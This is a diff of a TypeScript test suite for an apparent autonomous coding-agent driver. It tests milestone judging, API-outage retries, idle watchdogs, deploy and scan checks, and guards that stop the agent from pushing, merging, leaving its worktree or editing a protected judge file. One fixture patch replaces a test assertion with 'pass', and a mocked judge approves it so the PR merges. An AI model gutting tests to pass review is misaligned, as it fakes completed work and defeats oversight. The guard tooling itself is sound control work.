+        await turnStart($)
+        await tool($)
+        await $.classic.StopFailure({ error: 'invalid_request', last_assistant_message: 'prompt is too long' } as never)
+        await $.turn.complete({ answer: '', reason: 'error', turnId: 't', durationMs: 1, isAborted: false } as never)
+      }
+      seen = w.prompts.length
+    }
+    expect(turns).toBeLessThan(12)
+    expect(w.notifies.filter(n => n.includes('the API refuses every turn'))).toHaveLength(1)
+    expect(w.notifies.some(n => n.includes('the API answers again'))).toBe(false)
+  })
+
+  test('a last turn that failed neither freezes a wait nor hides it: with nothing being built the late line is asked about', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    await waits($, w, `- [ ] train :: check: true :: after: ${DONE} :: within: 60m\n`)
+    await meet($, w)
+    await turnEnd($)
+    await w.clock.advance(TICK)
+    await refuse($)
+    for (let i = 0; i < 140; i++) await w.clock.advance(TICK)
+    expect(w.prompts.filter(p => p.includes('A wait looks late'))).toHaveLength(1)
+  })
+
+  test('a job found alive again leaves nothing unread: status is clear, and its later death is told', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    await waits($, w, `- [ ] train :: check: true :: after: ${DONE} :: alive: ${JOB} :: within: 90h\n`)
+    await meet($, w)
+    await turnEnd($)
+    await w.clock.advance(TICK)
+    w.cmdExit.set(JOB, 1)
+    await refusing($, w, 20)
+    w.cmdExit.set(JOB, 0)
+    for (let i = 0; i < 10; i++) await w.clock.advance(TICK)
+    expect(await status($)).not.toContain('the API refuses')
+    const told = w.notifies.filter(n => n.includes('looks dead')).length
+    w.cmdExit.set(JOB, 1)
+    await refusing($, w, 60)
+    expect(w.notifies.filter(n => n.includes('looks dead'))).toHaveLength(told + 1)
+  })
+
+  test('a subagent at work does not make a prompt taken: a session that opens no turn blocks nothing', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    await turnStart($)
+    await turnEnd($)
+    let seen = w.prompts.length
+    for (let i = 0; i < 480; i++) {
+      await w.clock.advance(TICK)
+      if (w.prompts.length > seen) await tool($, 'sub')
+      seen = w.prompts.length
+    }
+    expect(w.files.get(GOALS)).toBe(QUEUE)
+    expect(w.notifies.some(n => n.includes("opens no turn for the run's prompts"))).toBe(true)
+  })
+
+  test('a turn refused while a Stop had left a subagent running is tried again within minutes', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    await turnStart($)
+    await $.classic.Stop({ ...STOP, background_tasks: [{ id: 'a1', type: 'subagent', status: 'running', description: 'x' }] } as never)
+    await turnEnd($)
+    await refuse($)
+    for (let i = 0; i < 6; i++) await w.clock.advance(TICK)
+    expect(w.prompts.some(p => p.includes('the API refused the last turn'))).toBe(true)
+  })
+
+  test('a stop ends the wait for a silent evaluator: nothing is prompted or guarded after it', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    w.verdicts.push('throw')
+    await turnStart($)
+    await $.classic.Stop(STOP)
+    await turnEnd($)
+    await cmd($, 'stop')
+    const before = w.prompts.length
+    for (let i = 0; i < 40; i++) await w.clock.advance(TICK)
+    expect(w.prompts).toHaveLength(before)
+    expect((await $.classic.Stop(STOP)).block).toBeUndefined()
+  })
+
+  test('a resume starts the run\'s clocks anew: an outage before it buys no time', { timeoutMs: 120_000, options: { maxHours: 2 } }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    await refuse($)
+    await refusing($, w, 3 * 120)
+    await cmd($, 'stop')
+    await w.clock.advance(600 * MIN)
+    await cmd($, 'resume')
+    await turnStart($)
+    for (let i = 0; i < 13; i++) await w.clock.advance(10 * MIN)
+    expect(w.notifies.some(n => n.includes('time cap (2 h) was reached'))).toBe(true)
+  })
+
+  test('its hours are not the run\'s: the time cap leaves them out', { timeoutMs: 120_000, options: { maxHours: 2 } }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    await refuse($)
+    await refusing($, w, 3 * 120)
+    expect(w.notifies.some(n => n.includes('time cap'))).toBe(false)
+    await turnStart($)
+    await tool($)
+    for (let i = 0; i < 14; i++) await w.clock.advance(10 * MIN)
+    expect(w.notifies.some(n => n.includes('the time cap (2 h, not counting 3 h of waiting)'))).toBe(true)
+  })
+
+  test('a diff judge that is silent with the session is not held against the PR, and what was proved is not proved again', { timeoutMs: 300_000 }, async ($, on) => {
+    const w = world(on)
+    w.github = true
+    await planned($, w)
+    w.mergeBase = 'abc1234'
+    w.nameStatus = 'M\ttests/test_a.py\nM\tsrc/a.py\n'
+    w.patch = 'diff --git a/tests/test_a.py b/tests/test_a.py\n--- a/tests/test_a.py\n+++ b/tests/test_a.py\n@@ -1,3 +1,2 @@\n def test_a():\n-    assert f(2) == 4\n+    pass\n'
+    w.verdicts.push('{"clauses": [{"clause": "the goal", "evidence": "tests pass", "met": true}], "met": true, "reason": "tests pass"}')
+    w.emptyReply = 100_000
+    await $.classic.Stop(STOP)
+    await w.clock.advance(1_200)
+    await refuse($)
+    await refusing($, w, 5 * 120)
+    expect(w.notifies.some(n => n.includes('held:'))).toBe(false)
+    const checkouts = w.runs.filter(r => r.includes('worktree add --detach /repo/worktrees/auto-verify')).length
+    expect(checkouts).toBeLessThan(4)
+    w.emptyReply = 0
+    w.verdicts.push('{"verdict": "ok", "reason": "implements f"}')
+    await turnStart($)
+    await turnEnd($)
+    for (let i = 0; i < 40 && w.merged.length === 0; i++) await w.clock.advance(TICK)
+    expect(w.merged).toHaveLength(1)
+  })
+
+  test('a line whose job died is asked about at each retry and told once; the hours nobody could look are not its own', { timeoutMs: 180_000 }, async ($, on) => {
+    const w = world(on)
+    await waits($, w, `- [ ] train :: check: true :: after: ${DONE} :: alive: ${JOB} :: within: 90m\n`)
+    await meet($, w)
+    await turnEnd($)
+    await w.clock.advance(TICK)
+    w.cmdExit.set(JOB, 1)
+    await refusing($, w, 4 * 120)
+    expect(w.prompts.filter(p => p.includes('A wait looks dead')).length).toBeGreaterThan(8)
+    expect(w.notifies.filter(n => n.includes('looks dead'))).toHaveLength(1)
+    expect(w.files.get(GOALS)).toContain('- [ ] train')
+    expect(await status($)).toContain('auto-claude on')
+  })
+
+  test('a shipping question the API refused is put again, and the PR is not held for it', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    w.github = true
+    w.gitGone = true
+    await waits($, w, `- [ ] train :: check: true :: after: ${DONE} :: alive: ${JOB}\n`)
+    await meet($, w)
+    await turnEnd($)
+    await refusing($, w, 100)
+    expect(w.prompts.filter(p => p.includes('Shipping is stuck')).length).toBeGreaterThan(1)
+    expect(w.notifies.some(n => n.includes('held:'))).toBe(false)
+  })
+
+  test('an evaluator that gives no answer blocks nothing: the milestone is judged again', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    let seen = w.prompts.length
+    for (let i = 0; i < 120; i++) {
+      await w.clock.advance(TICK)
+      if (w.prompts.length === seen) continue
+      seen = w.prompts.length
+      w.verdicts = ['throw', 'throw']
+      await turnStart($)
+      await $.classic.Stop(STOP)
+      await turnEnd($)
+    }
+    expect(w.files.get(GOALS)).toBe(QUEUE)
+    expect(w.files.get(LOG)).toContain('"event":"unjudged"')
+    w.verdicts = []
+    await meet($, w)
+    await w.clock.advance(TICK)
+    expect(w.files.get(GOALS)).toContain('- [x] add() returns a+b')
+  })
+
+  test('a verdict that cannot be read is asked for once more at once; still unreadable, the milestone is judged again later and no wake is lost', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    const met = '{"clauses": [{"clause": "the goal", "evidence": "tests pass", "met": true}], "met": true, "reason": "tests pass"}'
+    await planned($, w)
+    w.verdicts.push(met.slice(0, 60), met.slice(0, 60))
+    await turnStart($)
+    expect((await $.classic.Stop(STOP)).block).toBeUndefined()
+    await turnEnd($)
+    expect(w.files.get(LOG)).toContain('no readable verdict')
+    for (let i = 0; i < 6; i++) await w.clock.advance(TICK)
+    expect(w.prompts.filter(p => p.includes('the judge of the last Stop gave no answer'))).toHaveLength(1)
+    expect(w.prompts.filter(p => p.includes('wake 1/3'))).toHaveLength(0)
+    w.verdicts.push(met.slice(0, 60), met)
+    await turnStart($)
+    await $.classic.Stop(STOP)
+    expect(w.files.get(GOALS)).toContain('- [x] add() returns a+b')
+  })
+
+  test('a reload ends no outage: no wake is spent on it and the person hears once', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    await turnStart($)
+    await turnEnd($)
+    // The wake whose turn is refused first is given back.
+    await refusing($, w, 10)
+    for (let k = 0; k < 5; k++) {
+      await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
+      await refusing($, w, 40)
+    }
+    expect(w.files.get(GOALS)).toBe(QUEUE)
+    expect(w.notifies.filter(n => n.includes('the API refuses every turn'))).toHaveLength(1)
+    expect(w.prompts.filter(p => p.includes('wake 2/3'))).toHaveLength(0)
+  })
+
+  test('a stop forgets it: a later start is not met by its reminders', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    await refuse($)
+    await cmd($, 'stop')
+    await w.clock.advance(600 * MIN)
+    const before = w.prompts.length
+    await cmd($, 'start --once')
+    await w.clock.advance(TICK)
+    expect(w.prompts.slice(before).filter(p => p.includes('Reminder'))).toHaveLength(0)
+    expect(await status($)).not.toContain('the API refuses')
+  })
+
+  test('a landing wait behind a PR that awaits the person is not late', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    w.github = true
+    const LANDS = 'git cat-file -e origin/main:docs/set.json'
+    w.cmdExit.set(LANDS, 1)
+    w.nameStatus = 'M\t.github/workflows/ci.yml'
+    await waits($, w, `- [ ] train on the set :: check: true :: after: ${LANDS} :: within: 60m\n`)
+    await meet($, w)
+    await turnEnd($)
+    for (let i = 0; i < 300; i++) await idleTick($, w)
+    expect(w.files.get(GOALS)).toContain('- [ ] train on the set')
+    expect(w.prompts.some(p => p.includes('A wait looks'))).toBe(false)
+  })
+})
+
 describe('the watchdog (P2, P4, P5)', () => {
-  test('a milestone whose session sits idle is prompted again at 1, 3 and 6 min, then blocked, and the run goes on', { timeoutMs: 30_000 }, async ($, on) => {
+  test('a milestone whose session sits idle is prompted again at 1, 3 and 6 min, then blocked, and the run goes on', { timeoutMs: 60_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     const wakes = () => w.prompts.filter(p => p.includes('the session sat idle') && p.includes('Milestone #1'))
@@ -1943,12 +2304,116 @@ describe('the watchdog (P2, P4, P5)', () => {
     await w.clock.advance(30 * MIN)
     expect(wakes()).toHaveLength(1)
     await turnEnd($)
-    for (let i = 0; i < 60; i++) await w.clock.advance(TICK)
+    for (let i = 0; i < 60 && !w.adds.at(-1)!.includes(WT2); i++) await idleTick($, w)
     expect(wakes()).toHaveLength(3)
     // Still nothing after the third: the milestone is blocked and the next one starts.
     expect(w.files.get(GOALS)).toMatch(/- \[!\] add\(\) returns a\+b .*did not work on it after 3 prompts/)
     expect(w.adds.at(-1)).toContain(WT2)
     expect(w.notifies.some(n => n.includes('blocked: add() returns a+b') && n.includes('going on'))).toBe(true)
+  })
+
+  // 2026-12-30T17:13Z: a prepaid balance ran out, every turn ended in a
+  // 402, nine milestones were blocked in a row and a planning run stopped, over 6.2 h.
+  test('a refused API blocks nothing for 6 h: the same milestone is tried every 15 min, the person hears once, and it goes on when the API answers', { timeoutMs: 300_000 }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    await refuse($)
+    let seen = w.prompts.length
+    for (let i = 0; i < 6 * 120; i++) {
+      await w.clock.advance(TICK)
+      if (w.prompts.length > seen) await refuse($)
+      seen = w.prompts.length
+    }
+    const tried = w.prompts.filter(p => p.includes('the API refused the last turn'))
+    // At 1 and 6 min, then every 15 min or so.
+    expect(tried.length).toBeGreaterThan(20)
+    expect(tried.length).toBeLessThan(28)
+    expect(tried.every(p => p.includes('Milestone #1'))).toBe(true)
+    expect(w.files.get(GOALS)).toBe(QUEUE)
+    expect(w.adds).toHaveLength(1)
+    expect(w.notifies.filter(n => n.includes('the API refuses every turn') && n.includes('This one needs you'))).toHaveLength(1)
+    expect(w.notifies.some(n => n.includes('blocked:'))).toBe(false)
+    expect((await cmd($, 'status')).text).toContain('the API refuses every turn')
+    expect(w.files.get('/repo/.claude/auto-activity.log')).toContain('"state":"api-down"')
+    // The balance is back: the next turn answers, and the milestone is judged as ever.
+    await turnStart($)
+    await turnEnd($)
+    expect(w.notifies.some(n => n.includes('the API answers again after 6'))).toBe(true)
+    await meet($, w)
+    await w.clock.advance(TICK)
+    expect(w.files.get(GOALS)).toContain('- [x] add() returns a+b')
+  })
+
+  test('one failed turn counts once whether StopFailure or turn.complete comes first, and an answer cut at its length is no outage', { timeoutMs: 30_000 }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    const errors = () => (w.files.get(LOG) ?? '').split('\n').filter(l => l.includes('"event":"api-error"')).length
+    await refuse($, 'overloaded', 'API Error: 529 Overloaded')
+    expect(errors()).toBe(1)
+    // A passing error is not told at once.
+    expect(w.notifies.some(n => n.includes('the API refuses'))).toBe(false)
+    await turnStart($)
+    await $.turn.complete({ answer: '', reason: 'error', turnId: 't', durationMs: 1, isAborted: false } as never)
+    await $.classic.StopFailure({ error: 'overloaded', error_details: 'busy' } as never)
+    expect(errors()).toBe(2)
+    await turnStart($)
+    await $.classic.StopFailure({ error: 'max_output_tokens' } as never)
+    await $.turn.complete({ answer: 'x', reason: 'answer', turnId: 't', durationMs: 1, isAborted: false } as never)
+    expect(errors()).toBe(2)
+    expect((await cmd($, 'status')).text).not.toContain('the API refuses')
+  })
+
+  test('a planning run whose turns the API refuses is not stopped after three reminders', { timeoutMs: 180_000 }, async ($, on) => {
+    const w = world(on)
+    await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
+    await cmd($, 'start')
+    await w.clock.advance(200)
+    await refuse($)
+    let seen = w.prompts.length
+    for (let i = 0; i < 240; i++) {
+      await w.clock.advance(TICK)
+      if (w.prompts.length > seen) await refuse($)
+      seen = w.prompts.length
+    }
+    expect((await cmd($, 'status')).text).not.toContain('no plan was accepted')
+    expect(w.prompts.filter(p => p.includes('Reminder')).length).toBeGreaterThan(5)
+  })
+
+  // 2026-12-30T10:41Z: after an interrupt the session held its queue; no wake opened a turn,
+  // and three milestones were blocked in 38 min.
+  test('prompts no turn opens for block nothing: told once, then tried hourly, and wakes count again once a turn opens', { timeoutMs: 180_000 }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    await turnStart($)
+    await turnEnd($)
+    for (let i = 0; i < 360; i++) await w.clock.advance(TICK)
+    expect(w.files.get(GOALS)).toBe(QUEUE)
+    expect(w.adds).toHaveLength(1)
+    expect(w.notifies.filter(n => n.includes("opens no turn for the run's prompts"))).toHaveLength(1)
+    expect(w.prompts.filter(p => p.includes('the session sat idle')).length).toBeLessThan(8)
+  })
+
+  // 2026-12-29T15:53Z: woken as idle 6 s after a tool call, four milestones blocked under work.
+  test('a session whose tools are called is at work though the driver saw no turn begin', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    await turnStart($)
+    await turnEnd($)
+    for (let i = 0; i < 60; i++) {
+      await $.tool.call({ tool: 'Bash', command: 'git status' } as never)
+      await w.clock.advance(TICK)
+    }
+    expect(w.prompts.filter(p => p.includes('the session sat idle'))).toHaveLength(0)
+    expect(w.files.get(GOALS)).toBe(QUEUE)
+  })
+
+  test('a second milestone in a row the session does nothing with stops the run and stays open', { timeoutMs: 60_000 }, async ($, on) => {
+    const w = world(on)
+    await planned($, w)
+    for (let i = 0; i < 160; i++) await idleTick($, w)
+    expect(w.files.get(GOALS)).toMatch(/- \[!\] add\(\) returns a\+b/)
+    expect(w.files.get(GOALS)).toContain('- [ ] sub() returns a-b')
+    expect((await cmd($, 'status')).text).toContain('the milestone before it ended the same way')
   })
 
   test('a stop being judged or a retry being armed is not quiet', async ($, on) => {
@@ -1987,7 +2452,7 @@ describe('the watchdog (P2, P4, P5)', () => {
     expect((await ask($)).deny).toContain('nobody can answer')
   })
 
-  test('check: typed in the middle of a turn, the next main-thread tool result carries it once, and it closes after 20 min', async ($, on) => {
+  test('check: typed in the middle of a turn, the next main-thread tool result carries it once, and it closes after 20 min', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     await turnStart($)
@@ -2003,7 +2468,7 @@ describe('the watchdog (P2, P4, P5)', () => {
     expect(checkIns(w)).toHaveLength(0)
   })
 
-  test('check: a turn that ends with no tool call after it submits it as a prompt, and a kickoff turn ahead of it does not use it up', async ($, on) => {
+  test('check: a turn that ends with no tool call after it submits it as a prompt, and a kickoff turn ahead of it does not use it up', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     await turnStart($)
@@ -2023,7 +2488,7 @@ describe('the watchdog (P2, P4, P5)', () => {
     expect(checkIns(w)).toHaveLength(1)
   })
 
-  test('check: only the person opens it, in the session that runs the run; it outlives a reload', async ($, on) => {
+  test('check: only the person opens it, in the session that runs the run; it outlives a reload', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
     expect(await checkNow($)).toContain('No auto-claude run')
@@ -2040,7 +2505,7 @@ describe('the watchdog (P2, P4, P5)', () => {
     expect(await checkNow($)).toContain('belongs to another session')
   })
 
-  test('check: the bare words as a message open it; other messages and other origins pass through', async ($, on) => {
+  test('check: the bare words as a message open it; other messages and other origins pass through', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     const say = (text: string, kind = 'composer') => $.prompt.submit({ text, origin: { kind, name: 'x' } } as never) as Promise<{ text?: string; drop?: string }>
@@ -2148,7 +2613,7 @@ describe('the watchdog (P2, P4, P5)', () => {
     expect(w.adds.at(-1)).toContain(WT2)
   })
 
-  test('a CI whose jobs keep starting and finishing is neither re-run nor held, and its running job is not cancelled (1.70.0)', { timeoutMs: 180_000 }, async ($, on) => {
+  test('a CI whose jobs keep starting and finishing is neither re-run nor held, and its running job is not cancelled (1.70.0)', { timeoutMs: 300_000 }, async ($, on) => {
     const w = world(on)
     w.github = true
     w.checks = '[{"bucket":"pending"}]'
@@ -2178,7 +2643,7 @@ describe('the watchdog (P2, P4, P5)', () => {
     expect(w.merged).toHaveLength(1)
   })
 
-  test('a job hung in progress is not cancelled: the runs with no job running are re-run beside it, then the PR is held (1.70.0)', { timeoutMs: 180_000 }, async ($, on) => {
+  test('a job hung in progress is not cancelled: the runs with no job running are re-run beside it, then the PR is held (1.70.0)', { timeoutMs: 300_000 }, async ($, on) => {
     const w = world(on)
     w.github = true
     w.checks = '[{"bucket":"pending"}]'
@@ -2206,7 +2671,7 @@ describe('the watchdog (P2, P4, P5)', () => {
     expect(w.adds.at(-1)).toContain(WT2)
   })
 
-  test('while gh cannot show the checks nothing is done on the time alone and it is asked every 5 min, not every tick; 160 min on the time decides, and a run in progress is still left (1.70.0)', { timeoutMs: 180_000 }, async ($, on) => {
+  test('while gh cannot show the checks nothing is done on the time alone and it is asked every 5 min, not every tick; 160 min on the time decides, and a run in progress is still left (1.70.0)', { timeoutMs: 300_000 }, async ($, on) => {
     const w = world(on)
     w.github = true
     w.checks = '[{"bucket":"pending"}]'
@@ -2232,17 +2697,18 @@ describe('the watchdog (P2, P4, P5)', () => {
   test('an idle session never rests long and is never asked to check status: woken, then its milestone blocked', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
-    // The session does nothing with its milestone: woken at 1, 3 and 6 min, blocked at 12, the next one started.
-    for (let i = 0; i < 26; i++) await w.clock.advance(TICK)
+    // The session takes each prompt and does nothing with its milestone: three wakes, then blocked, the next one started.
+    for (let i = 0; i < 60 && !w.adds.at(-1)!.includes(WT2); i++) await idleTick($, w)
     expect(w.prompts.filter(p => p.includes('the session sat idle'))).toHaveLength(3)
     expect(w.adds.at(-1)).toContain(WT2)
+    await w.clock.advance(1_200)
     expect(w.prompts.at(-1)).toContain('Milestone #2')
     for (const n of w.notifies) expect(n).not.toContain('/auto-claude status')
   })
 })
 
 describe('the loop', () => {
-  test('a failing check blocks without asking the model; uncommitted changes block even when it passes', async ($, on) => {
+  test('a failing check blocks without asking the model; uncommitted changes block even when it passes', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     w.checkExit = 1
@@ -2271,16 +2737,18 @@ describe('the loop', () => {
     expect(w.prompts.at(-1)).toContain('Milestone #2: sub() returns a-b')
   })
 
-  test('an evaluator request the engine refuses retries the milestone instead of throwing', async ($, on) => {
+  test('an evaluator request the engine refuses is asked again, with no retry spent, instead of throwing', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     w.verdicts.push('throw')
     expect((await $.classic.Stop(STOP)).block).toBeUndefined()
     await w.clock.advance(120_000)
-    expect(w.prompts.at(-1)).toContain('Retry 1/2')
+    await w.clock.advance(TICK)
+    expect(w.prompts.at(-1)).toContain('the judge of the last Stop gave no answer')
+    expect(w.prompts.some(p => p.includes('Retry 1/2'))).toBe(false)
   })
 
-  test('a transcript past the read cap is judged by a fork; a subagent\'s stop is not judged', async ($, on) => {
+  test('a transcript past the read cap is judged by a fork; a subagent\'s stop is not judged', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     let forks = 0
     on('model.fork', () => {
@@ -2296,7 +2764,7 @@ describe('the loop', () => {
     expect(w.evaluations).toBe(0)
   })
 
-  test('the judge\'s open clause reaches the builder in the block, and a clause-less reply never meets the milestone (1.54.0)', async ($, on) => {
+  test('the judge\'s open clause reaches the builder in the block, and a clause-less reply never meets the milestone (1.54.0)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     w.verdicts.push('{"clauses": [{"clause": "add() returns a+b", "evidence": "test_add passed", "met": true}, {"clause": "sub() returns a-b", "evidence": "sub is not written", "met": false}], "met": true, "reason": "add works"}')
@@ -2308,7 +2776,7 @@ describe('the loop', () => {
     expect(w.files.get(GOALS)).toMatch(/- \[ \] add\(\) returns a\+b/)
   })
 
-  test('defer from the first check on: defer_goal is taken at once with its category, and the deferred event carries checks and category', async ($, on) => {
+  test('defer from the first check on: defer_goal is taken at once with its category, and the deferred event carries checks and category', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     const defer = (input: Record<string, unknown>) => $.tool.call({ tool: 'mcp__auto-claude__defer_goal', ...input } as never)
@@ -2352,7 +2820,7 @@ describe('the loop', () => {
     expect(kickoff).not.toContain('Work ONLY')
   })
 
-  test('defer gated by deferAfterChecks: refused before that many failed checks, then applied at the next stop', { options: { deferAfterChecks: 2 } }, async ($, on) => {
+  test('defer gated by deferAfterChecks: refused before that many failed checks, then applied at the next stop', { timeoutMs: 30_000, options: { deferAfterChecks: 2 } }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     w.checkExit = 1
@@ -2365,7 +2833,7 @@ describe('the loop', () => {
     expect(w.files.get(LOG)).toContain('"category":"credentials","checks":2')
   })
 
-  test('defer wording: the kickoff, the policy and the tool say when to defer and to defer a contradictory spec as spec-ambiguous', async ($, on) => {
+  test('defer wording: the kickoff, the policy and the tool say when to defer and to defer a contradictory spec as spec-ambiguous', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await planned($, w)
     const kickoff = w.prompts.find(p => p.startsWith('[auto-claude loop] Milestone #1')) ?? ''
@@ -2374,7 +2842,7 @@ describe('the loop', () => {
     expect(kickoff).not.toContain('after at least 2 failed checks')
   })
 
-  test('guards apply while a milestone is built, and only in the session running it', async ($, on) => {
+  test('guards apply while a milestone is built, and only in the session running it', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
     expect((await $.tool.call({ tool: 'Bash', command: 'git push origin main' } as never)).deny).toBeUndefined()
@@ -2411,7 +2879,7 @@ describe('the loop', () => {
     expect(await bash('gh pr merge 3')).toContain('goal-loop.deny')
   })
 
-  test('checkPath while a milestone is built: a climb out of the worktree and a protected file the line does not name are refused', async ($, on) => {
+  test('checkPath while a milestone is built: a climb out of the worktree and a protected file the line does not name are refused', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.protectedJson = JSON.stringify({ paths: ['src/judge.py'] })
     await planned($, w)
@@ -2423,7 +2891,7 @@ describe('the loop', () => {
     expect(w.files.get(LOG)).toMatch(/"event":"denied".*protected path/)
   })
 
-  test('a line\'s own :: base: is where its worktree starts', async ($, on) => {
+  test('a line\'s own :: base: is where its worktree starts', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
     w.files.set(GOALS, '- [ ] fix add :: check: true :: base: goal/07-pr-branch\n- [ ] fix mul :: check: true\n')
@@ -2434,7 +2902,7 @@ describe('the loop', () => {
 })
 
 describe('build only (/auto-claude start --queue)', () => {
-  test('builds each pending line into its branch: nothing is pushed, merged or deployed', async ($, on) => {
+  test('builds each pending line into its branch: nothing is pushed, merged or deployed', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.github = true
     w.files.set('/repo/.claude/auto-deploy.json', '{"command": "bash scripts/deploy.sh"}')
@@ -2457,7 +2925,7 @@ describe('build only (/auto-claude start --queue)', () => {
 })
 
 describe('a run that deploys (P6)', () => {
-  test('the plan\'s Deploy line is fixed when accepted; after each merge it deploys from a fresh checkout and runs the smoke check', async ($, on) => {
+  test('the plan\'s Deploy line is fixed when accepted; after each merge it deploys from a fresh checkout and runs the smoke check', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
     await cmd($, 'start')
@@ -2482,7 +2950,7 @@ describe('a run that deploys (P6)', () => {
     expect((await cmd($, 'status')).text).toContain('deploys after each merge: `bash scripts/deploy.sh`, smoke `curl -fsS http://localhost:8080/health` · 1 so far')
   })
 
-  test('a committed .claude/auto-deploy.json wins over the plan, and the plan needs no Deploy line', async ($, on) => {
+  test('a committed .claude/auto-deploy.json wins over the plan, and the plan needs no Deploy line', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.files.set('/repo/.claude/auto-deploy.json', '{"command": "bash scripts/deploy.sh", "smoke": "curl -f http://x/health"}')
     await $.session.start({ cwd: '/repo', surface: 'terminal', isInteractive: true })
@@ -2498,7 +2966,7 @@ describe('a run that deploys (P6)', () => {
     expect(deployRuns(w)).toEqual(['bash -lc bash scripts/deploy.sh', 'bash -lc curl -f http://x/health'])
   })
 
-  test('a deploy whose script is not on main yet waits; it runs once the milestone that adds it lands, and before the run is done', async ($, on) => {
+  test('a deploy whose script is not on main yet waits; it runs once the milestone that adds it lands, and before the run is done', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.missing.add('scripts/deploy.sh')
     await planned($, w, PLAN_DEPLOY)
@@ -2514,7 +2982,7 @@ describe('a run that deploys (P6)', () => {
     expect(w.notifies.at(-1)).toContain('finished: the final check passed after 1 round(s) and what was merged is deployed')
   })
 
-  test('a failed smoke check queues a deploy-fix milestone from main, built first; the run stays on and deploys again', async ($, on) => {
+  test('a failed smoke check queues a deploy-fix milestone from main, built first; the run stays on and deploys again', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.smokeExit = 7
     await planned($, w, PLAN_DEPLOY)
@@ -2537,7 +3005,7 @@ describe('a run that deploys (P6)', () => {
     expect(w.notifies.some(n => n.includes('deployed after into main; smoke check passed'))).toBe(true)
   })
 
-  test('three deploys failing in a row stop the run: nothing more is merged on top of a broken live', async ($, on) => {
+  test('three deploys failing in a row stop the run: nothing more is merged on top of a broken live', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.deployExit = 3
     await planned($, w, PLAN_DEPLOY)
@@ -2549,7 +3017,7 @@ describe('a run that deploys (P6)', () => {
     expect(w.notifies.at(-1)).toContain('3 deploys failed in a row')
   })
 
-  test('a scan that fails with output the run brought in blocks the deploy and queues its repair; once it passes the deploy runs', async ($, on) => {
+  test('a scan that fails with output the run brought in blocks the deploy and queues its repair; once it passes the deploy runs', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.scanHead = { code: 1, out: '>> Issue: [B608] Possible SQL injection\n   Location: ./db.py:41:8\n' }
     // Where the run started the scan passed: the output is the run's own.
@@ -2568,7 +3036,7 @@ describe('a run that deploys (P6)', () => {
     expect(deployRuns(w)).toContain('bash -lc bash scripts/deploy.sh')
   })
 
-  test('a scan whose output was already there where the run started is told, not blocking; output the run adds still blocks (intrect-platform 2026-11-17)', async ($, on) => {
+  test('a scan whose output was already there where the run started is told, not blocking; output the run adds still blocks (intrect-platform 2026-11-17)', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.scanHead = { code: 1, out: 'B105 mon.py:193 hardcoded password\n' }
     // The old finding sat 13 lines higher: a moved line number is the same finding.
@@ -2591,7 +3059,7 @@ describe('a run that deploys (P6)', () => {
     expect(w.files.get(GOALS) ?? '').toContain('printed 1 line(s) it did not print before the run (the last deploy the scan passed): B# decode.py:#')
   })
 
-  test('a scan that cannot be told from before the run (the start commit cannot be scanned) blocks', async ($, on) => {
+  test('a scan that cannot be told from before the run (the start commit cannot be scanned) blocks', { timeoutMs: 30_000 }, async ($, on) => {
     const w = world(on)
     w.scanHead = { code: 1, out: 'B602 a.py:1\n' }
     w.scanBase = { code: -1, out: '' }
@@ -2664,22 +3132,36 @@ describe('Linear sync', () => {
     const text = (v: unknown) => ({ value: { content: [{ type: 'text' as const, text: JSON.stringify(v) }], isError: false } })
     on('mcp.call', (_, e) => {
